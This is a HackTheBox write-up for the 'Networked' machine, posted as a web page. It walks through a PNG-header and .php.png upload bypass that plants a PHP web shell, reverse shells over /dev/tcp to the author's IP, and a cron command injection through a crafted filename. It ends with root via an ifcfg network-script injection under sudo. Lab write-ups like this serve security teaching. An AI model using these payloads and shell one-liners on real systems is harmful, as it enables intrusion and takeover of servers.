@@ -1,0 +1,584 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/networked.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Networked - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-easy">easy</span>
+                    <span class="article-cat">· linux / web</span>
+                </div>
+
+                <h1>Networked</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Networked</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">exposed /backup/backup.tar source leak</span>
+                    <span class="tag">upload filter bypass (png magic bytes + .php.png)</span>
+                    <span class="tag">cron command injection via filename (check_attack.php)</span>
+                    <span class="tag">sudo ifcfg network-scripts injection (changename.sh)</span>
+                </div>
+
+                <img src="../../images/hackthebox/networked/index.png" alt="Networked Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+
+                <h2>Recon</h2>
+
+                <p>Starting with <code>nmap</code>. SSH on 22 and Apache on 80, with 443 closed. The banner already says a lot: CentOS, Apache 2.4.6 and <strong>PHP 5.4.16</strong>, all very old.</p>
+
+                <pre><code>[networked] cat nmap
+# Nmap 7.98 scan initiated Tue Nov 24 13:58:16 2026 as: nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.107.207
+Nmap scan report for 10.129.107.207
+Host is up (0.16s latency).
+Not shown: 65431 filtered tcp ports (no-response), 101 filtered tcp ports (host-prohibited)
+PORT    STATE  SERVICE VERSION
+22/tcp  open   ssh     OpenSSH 7.4 (protocol 2.0)
+| ssh-hostkey:
+|   2048 22:75:d7:a7:4f:81:a7:af:52:66:e5:27:44:b1:01:5b (RSA)
+|   256 2d:63:28:fc:a2:99:c7:d4:35:b9:45:9a:4b:38:f9:c8 (ECDSA)
+|_  256 73:cd:a0:5b:84:10:7d:a7:1c:7c:61:1d:f5:54:cf:c4 (ED25519)
+80/tcp  open   http    Apache httpd 2.4.6 ((CentOS) PHP/5.4.16)
+|_http-server-header: Apache/2.4.6 (CentOS) PHP/5.4.16
+| http-methods:
+|_  Supported Methods: GET HEAD POST OPTIONS
+|_http-title: Site doesn't have a title (text/html; charset=UTF-8).
+443/tcp closed https
+
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Tue Nov 24 14:00:07 2026 -- 1 IP address (1 host up) scanned in 111.41 seconds</code></pre>
+
+                <p>The index page is a placeholder for a "new FaceMash", and an HTML comment hints that an upload feature and a gallery exist but are not linked yet:</p>
+
+                <pre><code>[networked] curl -i 10.129.107.207
+HTTP/1.1 200 OK
+Date: Tue, 24 Nov 2026 16:57:50 GMT
+Server: Apache/2.4.6 (CentOS) PHP/5.4.16
+X-Powered-By: PHP/5.4.16
+Content-Length: 229
+Content-Type: text/html; charset=UTF-8
+
+&lt;html&gt;
+&lt;body&gt;
+Hello mate, we're building the new FaceMash!&lt;/br&gt;
+Help by funding us and be the new Tyler&amp;Cameron!&lt;/br&gt;
+Join us at the pool party this Sat to get a glimpse
+&lt;!-- upload and gallery not yet linked --&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+
+                <p>Fuzzing for directories and files finds both of them, plus a <code>/backup</code> directory:</p>
+
+                <pre><code>[networked] ffuf -u 'http://10.129.107.207/FUZZ' -mc all -t 100 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-directories-lowercase.txt  -fw 18,19,20
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://10.129.107.207/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-directories-lowercase.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 100
+ :: Matcher          : Response status: all
+ :: Filter           : Response words: 18,19,20
+________________________________________________
+
+uploads                 [Status: 301, Size: 238, Words: 14, Lines: 8, Duration: 3813ms]
+backup                  [Status: 301, Size: 237, Words: 14, Lines: 8, Duration: 5880ms]
+:: Progress: [56162/56162] :: Job [1/1] :: 614 req/sec :: Duration: [0:01:37] :: Errors: 0 ::
+
+[networked] ffuf -u 'http://10.129.107.207/FUZZ' -mc all -t 100 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-files-lowercase.txt  -fw 18,19,20,15
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://10.129.107.207/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/wordlists/SecLists/Discovery/Web-Content/raft-large-files-lowercase.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 100
+ :: Matcher          : Response status: all
+ :: Filter           : Response words: 18,19,20,15
+________________________________________________
+
+index.php               [Status: 200, Size: 229, Words: 33, Lines: 9, Duration: 167ms]
+.                       [Status: 200, Size: 229, Words: 33, Lines: 9, Duration: 167ms]
+upload.php              [Status: 200, Size: 169, Words: 11, Lines: 6, Duration: 166ms]
+photos.php              [Status: 200, Size: 1302, Words: 68, Lines: 23, Duration: 162ms]
+lib.php                 [Status: 200, Size: 0, Words: 1, Lines: 1, Duration: 166ms]
+:: Progress: [35325/35325] :: Job [1/1] :: 604 req/sec :: Duration: [0:00:58] :: Errors: 0 ::</code></pre>
+
+                <p><code>/backup/</code> has a directory listing with a single <code>backup.tar</code>, and it holds the source of the four PHP files above:</p>
+
+                <pre><code>[networked] tar -xvf ~/Downloads/backup.tar
+index.php
+lib.php
+photos.php
+upload.php</code></pre>
+
+                <h2>Reading the upload source</h2>
+
+                <p><code>upload.php</code> takes a file in <code>myFile</code> and runs three checks before saving it to <code>/var/www/html/uploads/</code>:</p>
+
+                <pre><code>&lt;?php
+require '/var/www/html/lib.php';
+
+define("UPLOAD_DIR", "/var/www/html/uploads/");
+
+if( isset($_POST['submit']) ) {
+  if (!empty($_FILES["myFile"])) {
+    $myFile = $_FILES["myFile"];
+
+    if (!(check_file_type($_FILES["myFile"]) &amp;&amp; filesize($_FILES['myFile']['tmp_name']) &lt; 60000)) {
+      echo '&lt;pre&gt;Invalid image file.&lt;/pre&gt;';
+      displayform();
+    }
+
+    if ($myFile["error"] !== UPLOAD_ERR_OK) {
+        echo "&lt;p&gt;An error occurred.&lt;/p&gt;";
+        displayform();
+        exit;
+    }
+
+    //$name = $_SERVER['REMOTE_ADDR'].'-'. $myFile["name"];
+    list ($foo,$ext) = getnameUpload($myFile["name"]);
+    $validext = array('.jpg', '.png', '.gif', '.jpeg');
+    $valid = false;
+    foreach ($validext as $vext) {
+      if (substr_compare($myFile["name"], $vext, -strlen($vext)) === 0) {
+        $valid = true;
+      }
+    }
+
+    if (!($valid)) {
+      echo "&lt;p&gt;Invalid image file&lt;/p&gt;";
+      displayform();
+      exit;
+    }
+    $name = str_replace('.','_',$_SERVER['REMOTE_ADDR']).'.'.$ext;
+
+    $success = move_uploaded_file($myFile["tmp_name"], UPLOAD_DIR . $name);
+    if (!$success) {
+        echo "&lt;p&gt;Unable to save file.&lt;/p&gt;";
+        exit;
+    }
+    echo "&lt;p&gt;file uploaded, refresh gallery&lt;/p&gt;";
+
+    // set proper permissions on the new file
+    chmod(UPLOAD_DIR . $name, 0644);
+  }
+} else {
+  displayform();
+}
+?&gt;</code></pre>
+
+                <p>The helpers live in <code>lib.php</code> (which is why it returns an empty page when requested directly):</p>
+
+                <pre><code>&lt;?php
+
+function getnameCheck($filename) {
+  $pieces = explode('.',$filename);
+  $name= array_shift($pieces);
+  $name = str_replace('_','.',$name);
+  $ext = implode('.',$pieces);
+  #echo "name $name - ext $ext\n";
+  return array($name,$ext);
+}
+
+function getnameUpload($filename) {
+  $pieces = explode('.',$filename);
+  $name= array_shift($pieces);
+  $name = str_replace('_','.',$name);
+  $ext = implode('.',$pieces);
+  return array($name,$ext);
+}
+
+function check_ip($prefix,$filename) {
+  //echo "prefix: $prefix - fname: $filename&lt;br&gt;\n";
+  $ret = true;
+  if (!(filter_var($prefix, FILTER_VALIDATE_IP))) {
+    $ret = false;
+    $msg = "4tt4ck on file ".$filename.": prefix is not a valid ip ";
+  } else {
+    $msg = $filename;
+  }
+  return array($ret,$msg);
+}
+
+function file_mime_type($file) {
+  $regexp = '/^([a-z\-]+\/[a-z0-9\-\.\+]+)(;\s.+)?$/';
+  if (function_exists('finfo_file')) {
+    $finfo = finfo_open(FILEINFO_MIME);
+    if (is_resource($finfo)) // It is possible that a FALSE value is returned, if there is no magic MIME database file found on the system
+    {
+      $mime = @finfo_file($finfo, $file['tmp_name']);
+      finfo_close($finfo);
+      if (is_string($mime) &amp;&amp; preg_match($regexp, $mime, $matches)) {
+        $file_type = $matches[1];
+        return $file_type;
+      }
+    }
+  }
+  if (function_exists('mime_content_type'))
+  {
+    $file_type = @mime_content_type($file['tmp_name']);
+    if (strlen($file_type) &gt; 0) // It's possible that mime_content_type() returns FALSE or an empty string
+    {
+      return $file_type;
+    }
+  }
+  return $file['type'];
+}
+
+function check_file_type($file) {
+  $mime_type = file_mime_type($file);
+  if (strpos($mime_type, 'image/') === 0) {
+      return true;
+  } else {
+      return false;
+  }
+}
+
+function displayform() {
+?&gt;
+&lt;form action="&lt;?php echo $_SERVER['PHP_SELF']; ?&gt;" method="post" enctype="multipart/form-data"&gt;
+ &lt;input type="file" name="myFile"&gt;
+ &lt;br&gt;
+&lt;input type="submit" name="submit" value="go!"&gt;
+&lt;/form&gt;
+&lt;?php
+  exit();
+}
+
+
+?&gt;</code></pre>
+
+                <p>Each check is weak on its own, and together they still leave a gap:</p>
+
+                <ul>
+                    <li><strong>Content check:</strong> <code>file_mime_type()</code> calls <code>finfo_file()</code> on the temporary file, which is libmagic. libmagic only looks at the first bytes (the signature), so any file that starts with a PNG header is <code>image/png</code>, no matter what follows it. The <code>Content-Type</code> I send is ignored because finfo is available.</li>
+                    <li><strong>Extension check:</strong> <code>substr_compare($myFile["name"], $vext, -strlen($vext))</code> only verifies that the name <em>ends</em> with <code>.png</code>/<code>.jpg</code>/<code>.gif</code>/<code>.jpeg</code>. It says nothing about what comes before it, so <code>test.php.png</code> passes.</li>
+                    <li><strong>Saved name:</strong> the basename is replaced by my IP with underscores, but <code>getnameUpload()</code> splits on the <em>first</em> dot and keeps everything after it as the extension. For <code>test.php.png</code> that is <code>php.png</code>, so the file is stored as <code>10_10_14_241.php.png</code> and the <code>.php</code> survives.</li>
+                </ul>
+
+                <p>The last piece is on the Apache side: this CentOS box hands any file with <code>.php</code> anywhere in its name to the PHP interpreter, not only names ending in <code>.php</code> (the classic <code>AddHandler</code> behaviour, since <code>mod_mime</code> considers every extension in a filename). So <code>10_10_14_241.php.png</code> under <code>/uploads/</code> gets executed. <code>photos.php</code> is the gallery: it lists the files in <code>uploads/</code> whose prefix is a valid IP, which is how I can see what I uploaded.</p>
+
+                <h2>Exploitation</h2>
+
+                <h3>PNG header + .php.png for RCE as apache</h3>
+
+                <p>I uploaded a real PNG through the form, intercepted the request in Burp, kept only the first bytes of the image (the PNG signature <code>89 50 4E 47 0D 0A 1A 0A</code> and the start of the IHDR chunk), renamed the file to <code>test.php.png</code> and appended PHP after the header. A <code>phpinfo()</code> first, to confirm the file is executed. The request below is copied from my notes, where the non-printable header bytes show up in <code>cat -v</code> notation (<code>M-BM-^I</code> is the <code>0x89</code> that opens the PNG signature, <code>^Z</code> is <code>0x1a</code> and <code>^@</code> is a null byte):</p>
+
+                <pre><code>POST /upload.php HTTP/1.1
+Host: 10.129.107.213
+Content-Length: 314
+Cache-Control: max-age=0
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36
+Origin: http://10.129.107.213
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundarywHuaICJbCp4RlJG9
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/jxl,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://10.129.107.213/upload.php
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-US,en;q=0.9
+Connection: keep-alive
+
+------WebKitFormBoundarywHuaICJbCp4RlJG9
+Content-Disposition: form-data; name="myFile"; filename="test.php.png"
+Content-Type: image/png
+
+M-BM-^IPNG
+^Z
+^@^@^@
+M-BM-^B&lt;?php phpinfo();?&gt;
+------WebKitFormBoundarywHuaICJbCp4RlJG9
+Content-Disposition: form-data; name="submit"
+
+go!
+------WebKitFormBoundarywHuaICJbCp4RlJG9--</code></pre>
+
+                <p>(The box was reset at this point, so the IP changes from <code>.207</code> to <code>.213</code>.) With that working, I replaced the payload with <code>&lt;?php system($_GET[0]);?&gt;</code> and requested the stored file at <code>http://10.129.107.213/uploads/10_10_14_241.php.png?0=id</code>. The PNG bytes come back as junk, followed by the command output:</p>
+
+                <pre><code>HTTP/1.1 200 OK
+Date: Tue, 24 Nov 2026 18:01:17 GMT
+Server: Apache/2.4.6 (CentOS) PHP/5.4.16
+X-Powered-By: PHP/5.4.16
+Content-Length: 61
+Keep-Alive: timeout=5, max=100
+Connection: Keep-Alive
+Content-Type: text/html; charset=UTF-8
+
+M-BM-^IPNG
+^Z
+^@^@^@
+M-BM-^Buid=48(apache) gid=48(apache) groups=48(apache)</code></pre>
+
+                <p>A reverse shell through the same parameter, then a PTY upgrade with python2 (there is no python3 on the box):</p>
+
+                <pre><code>GET /uploads/10_10_14_241.php.png?0=sh+-i+&gt;%26+/dev/tcp/10.10.14.241/35337+0&gt;%261
+
+[networked] nc -lnvp 35337
+Listening on 0.0.0.0 35337
+Connection received on 10.129.107.213 60810
+sh: no job control in this shell
+sh-4.2$ python3 --version
+python3 --version
+sh: python3: command not found
+sh-4.2$ python --version
+python --version
+Python 2.7.5
+sh-4.2$ python -c 'import pty;pty.spawn("/bin/bash")'
+python -c 'import pty;pty.spawn("/bin/bash")'
+bash-4.2$ ^Z
+[1]  + 583405 suspended  nc -lnvp 35337
+[networked] stty raw -echo; fg
+[1]  + 583405 continued  nc -lnvp 35337
+
+bash-4.2$
+bash-4.2$ export TERM=xterm
+bash-4.2$ stty rows 62 columns 272
+bash-4.2$
+bash-4.2$ id
+uid=48(apache) gid=48(apache) groups=48(apache)
+bash-4.2$</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <h3>apache to guly: command injection through a filename in a cron script</h3>
+
+                <p>The only real user is <code>guly</code>, and his home is readable. Next to the flag (which <code>apache</code> cannot read) there is a crontab and the PHP script it runs every three minutes:</p>
+
+                <pre><code>bash-4.2$ cat /etc/passwd | grep bash
+root:x:0:0:root:/root:/bin/bash
+guly:x:1000:1000:guly:/home/guly:/bin/bash
+
+bash-4.2$ pwd
+/home/guly
+bash-4.2$ ls -la
+total 28
+drwxr-xr-x. 2 guly guly 4096 Sep  6  2022 .
+drwxr-xr-x. 3 root root   18 Jul  2  2019 ..
+lrwxrwxrwx. 1 root root    9 Sep  7  2022 .bash_history -&gt; /dev/null
+-rw-r--r--. 1 guly guly   18 Oct 30  2018 .bash_logout
+-rw-r--r--. 1 guly guly  193 Oct 30  2018 .bash_profile
+-rw-r--r--. 1 guly guly  231 Oct 30  2018 .bashrc
+-r--r--r--. 1 root root  782 Oct 30  2018 check_attack.php
+-rw-r--r--  1 root root   44 Oct 30  2018 crontab.guly
+-r--------. 1 guly guly   33 Nov 24 18:51 user.txt
+bash-4.2$ cat crontab.guly
+*/3 * * * * php /home/guly/check_attack.php</code></pre>
+
+                <pre><code>bash-4.2$ cat /home/guly/check_attack.php
+&lt;?php
+require '/var/www/html/lib.php';
+$path = '/var/www/html/uploads/';
+$logpath = '/tmp/attack.log';
+$to = 'guly';
+$msg= '';
+$headers = "X-Mailer: check_attack.php\r\n";
+
+$files = array();
+$files = preg_grep('/^([^.])/', scandir($path));
+
+foreach ($files as $key =&gt; $value) {
+	$msg='';
+  if ($value == 'index.html') {
+	continue;
+  }
+  #echo "-------------\n";
+
+  #print "check: $value\n";
+  list ($name,$ext) = getnameCheck($value);
+  $check = check_ip($name,$value);
+
+  if (!($check[0])) {
+    echo "attack!\n";
+    # todo: attach file
+    file_put_contents($logpath, $msg, FILE_APPEND | LOCK_EX);
+
+    exec("rm -f $logpath");
+    exec("nohup /bin/rm -f $path$value &gt; /dev/null 2&gt;&amp;1 &amp;");
+    echo "rm -f $path$value\n";
+    mail($to, $msg, $msg, $headers, "-F$value");
+  }
+}
+
+?&gt;</code></pre>
+
+                <p>This is guly's cleanup job for the upload folder. For every file in <code>uploads/</code> it takes the part before the first dot, turns underscores back into dots and checks it with <code>filter_var($prefix, FILTER_VALIDATE_IP)</code> (that is <code>check_ip()</code> in <code>lib.php</code>). Files whose prefix is not a valid IP are treated as an "attack" and deleted with <code>exec("nohup /bin/rm -f $path$value &gt; /dev/null 2&gt;&amp;1 &amp;")</code>. <code>$value</code> is the raw filename, concatenated straight into a shell command with no escaping. So the filename itself is the injection point, and the code only reaches it when the name is <em>not</em> a valid IP, which is trivial to arrange. The <code>uploads/</code> directory is world-writable, so as <code>apache</code> I can create any filename there with <code>touch</code>.</p>
+
+                <p>A filename cannot contain <code>/</code>, so I build slashes with <code>${PATH:0:1}</code> (the first character of <code>$PATH</code>, which is always <code>/</code>). <code>exec()</code> goes through <code>/bin/sh</code>, which is bash on CentOS, so that substring expansion works. A first test, run from inside <code>/var/www/html/uploads</code>, that writes the output of <code>id</code> into the uploads folder:</p>
+
+                <pre><code>bash-4.2$ touch -- '127_0_0_4;id &gt; ${PATH:0:1}var${PATH:0:1}www${PATH:0:1}html${PATH:0:1}uploads${PATH:0:1}id.png'</code></pre>
+
+                <p>The part before the first dot becomes <code>127.0.0.4;id &gt; ${PATH:0:1}var${PATH:0:1}www${PATH:0:1}html${PATH:0:1}uploads${PATH:0:1}id</code>, which is not a valid IP, so the cron builds <code>nohup /bin/rm -f /var/www/html/uploads/127_0_0_4;id &gt; /var/www/html/uploads/id.png &gt; /dev/null 2&gt;&amp;1 &amp;</code>. Listing the folder right after the <code>touch</code> and again once the cron has fired, a new <code>id.png</code> appears, <strong>owned by guly</strong>:</p>
+
+                <pre><code>bash-4.2$ ls -la
+total 36
+drwxrwxrwx. 2 root   root   4096 Nov 24 19:49 .
+drwxr-xr-x. 4 root   root   4096 Jul  9  2019 ..
+-rw-r--r--  1 apache apache   38 Nov 24 18:58 10_10_14_241.php.png
+-rw-r--r--  1 apache apache   31 Nov 24 18:56 10_10_14_241.png
+-rw-r--r--. 1 root   root   3915 Oct 30  2018 127_0_0_1.png
+-rw-r--r--. 1 root   root   3915 Oct 30  2018 127_0_0_2.png
+-rw-r--r--. 1 root   root   3915 Oct 30  2018 127_0_0_3.png
+-rw-r--r--. 1 root   root   3915 Oct 30  2018 127_0_0_4.png
+-rw-r--r--  1 apache apache    0 Nov 24 19:49 127_0_0_4;id &gt; ${PATH:0:1}var${PATH:0:1}www${PATH:0:1}html${PATH:0:1}uploads${PATH:0:1}id.png
+-r--r--r--. 1 root   root      2 Oct 30  2018 index.html
+bash-4.2$ ls -la
+total 36
+drwxrwxrwx. 2 root   root   4096 Nov 24 19:51 .
+drwxr-xr-x. 4 root   root   4096 Jul  9  2019 ..
+-rw-r--r--  1 apache apache   38 Nov 24 18:58 10_10_14_241.php.png
+-rw-r--r--  1 apache apache   31 Nov 24 18:56 10_10_14_241.png
+-rw-r--r--. 1 root   root   3915 Oct 30  2018 127_0_0_1.png
+-rw-r--r--. 1 root   root   3915 Oct 30  2018 127_0_0_2.png
+-rw-r--r--. 1 root   root   3915 Oct 30  2018 127_0_0_3.png
+-rw-r--r--. 1 root   root   3915 Oct 30  2018 127_0_0_4.png
+-rw-r--r--  1 apache apache    0 Nov 24 19:49 127_0_0_4;id &gt; ${PATH:0:1}var${PATH:0:1}www${PATH:0:1}html${PATH:0:1}uploads${PATH:0:1}id.png
+-rw-r--r--  1 guly   guly      0 Nov 24 19:51 id.png
+-r--r--r--. 1 root   root      2 Oct 30  2018 index.html</code></pre>
+
+                <p>The file is empty because the script appends its own <code>&gt; /dev/null</code> after my redirect, and when a command has two stdout redirects the last one wins (the first file is still created). The ownership is the proof that my command ran as <code>guly</code>. For the real payload I end the injected command with <code>;echo</code>, so the trailing <code>&gt; /dev/null 2&gt;&amp;1 &amp;</code> attaches to a harmless <code>echo</code> instead of my shell. The callback lands as <code>guly</code>, who can read <code>user.txt</code> in his home:</p>
+
+                <pre><code>touch -- '127_0_0_4;bash -c "bash -i &gt;&amp; ${PATH:0:1}dev${PATH:0:1}tcp${PATH:0:1}10.10.14.241${PATH:0:1}4444 0&gt;&amp;1";echo'
+
+[networked] nc -lnvp 4444
+Listening on 0.0.0.0 4444
+Connection received on 10.129.107.213 52798
+bash: no job control in this shell
+[guly@networked ~]$ id
+id
+uid=1000(guly) gid=1000(guly) groups=1000(guly)
+[guly@networked ~]$</code></pre>
+
+                <p>The same <code>$value</code> also reaches <code>mail()</code> as <code>-F$value</code>, an extra argument to sendmail, but the <code>exec()</code> is the easier sink.</p>
+
+                <h3>guly to root: sudo changename.sh and ifcfg injection</h3>
+
+                <p><code>guly</code> can run one script as root without a password:</p>
+
+                <pre><code>[guly@networked ~]$ sudo -l
+Matching Defaults entries for guly on networked:
+    !visiblepw, always_set_home, match_group_by_gid, always_query_group_plugin, env_reset, env_keep="COLORS DISPLAY HOSTNAME HISTSIZE KDEDIR LS_COLORS", env_keep+="MAIL PS1 PS2 QTDIR USERNAME LANG LC_ADDRESS LC_CTYPE", env_keep+="LC_COLLATE LC_IDENTIFICATION
+    LC_MEASUREMENT LC_MESSAGES", env_keep+="LC_MONETARY LC_NAME LC_NUMERIC LC_PAPER LC_TELEPHONE", env_keep+="LC_TIME LC_ALL LANGUAGE LINGUAS _XKB_CHARSET XAUTHORITY", secure_path=/sbin\:/bin\:/usr/sbin\:/usr/bin
+
+User guly may run the following commands on networked:
+    (root) NOPASSWD: /usr/local/sbin/changename.sh
+
+[guly@networked ~]$ cat /usr/local/sbin/changename.sh
+#!/bin/bash -p
+cat &gt; /etc/sysconfig/network-scripts/ifcfg-guly &lt;&lt; EoF
+DEVICE=guly0
+ONBOOT=no
+NM_CONTROLLED=no
+EoF
+
+regexp="^[a-zA-Z0-9_\ /-]+$"
+
+for var in NAME PROXY_METHOD BROWSER_ONLY BOOTPROTO; do
+	echo "interface $var:"
+	read x
+	while [[ ! $x =~ $regexp ]]; do
+		echo "wrong input, try again"
+		echo "interface $var:"
+		read x
+	done
+	echo $var=$x &gt;&gt; /etc/sysconfig/network-scripts/ifcfg-guly
+done
+
+/sbin/ifup guly0</code></pre>
+
+                <p>It writes four of my answers into an interface config file and then brings the interface up. The input filter only allows letters, digits, underscore, space, <code>/</code> and <code>-</code>, but it allows the space, and that is the whole bug. On CentOS/RHEL the <code>ifcfg-*</code> files under <code>/etc/sysconfig/network-scripts/</code> are not parsed as key/value data: <code>ifup</code> <strong>sources them with bash</strong>. A line like <code>NAME=Network /bin/id</code> is read by bash as "run <code>/bin/id</code> with the environment variable <code>NAME=Network</code>", so everything after the first space runs as a command, and <code>ifup</code> runs as root under sudo. This is the <a href="https://hacktricks.wiki/en/linux-hardening/linux-basics/linux-privilege-escalation/index.html#etcsysconfignetwork-scripts-centosredhat">network-scripts privesc documented on HackTricks</a>.</p>
+
+                <pre><code>[guly@networked ~]$ sudo /usr/local/sbin/changename.sh
+interface NAME:
+Network /bin/id
+interface PROXY_METHOD:
+yes
+interface BROWSER_ONLY:
+yes
+interface BOOTPROTO:
+yes
+uid=0(root) gid=0(root) groups=0(root)
+uid=0(root) gid=0(root) groups=0(root)
+ERROR     : [/etc/sysconfig/network-scripts/ifup-eth] Device guly0 does not seem to be present, delaying initialization.</code></pre>
+
+                <p><code>id</code> runs twice as root because the config is sourced by both <code>ifup</code> and <code>ifup-eth</code>. The regex limits what the command can be: quotes, <code>+</code> and dots are rejected, so <code>chmod u+s /bin/bash</code> or <code>cat /root/root.txt</code> do not get through. A path with no dots in it does, and <code>/bin/bash</code> is enough to drop straight into a root shell:</p>
+
+                <pre><code>[guly@networked ~]$ sudo /usr/local/sbin/changename.sh
+interface NAME:
+network 'chmod u+s /bin/bash'
+wrong input, try again
+interface NAME:
+chmod u+s /bin/bash
+wrong input, try again
+interface NAME:
+cat /root/root.txt
+wrong input, try again
+interface NAME:
+Network /bin/bash
+interface PROXY_METHOD:
+1
+interface BROWSER_ONLY:
+1
+interface BOOTPROTO:
+1
+[root@networked network-scripts]# id
+uid=0(root) gid=0(root) groups=0(root)
+[root@networked network-scripts]#</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Networked</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
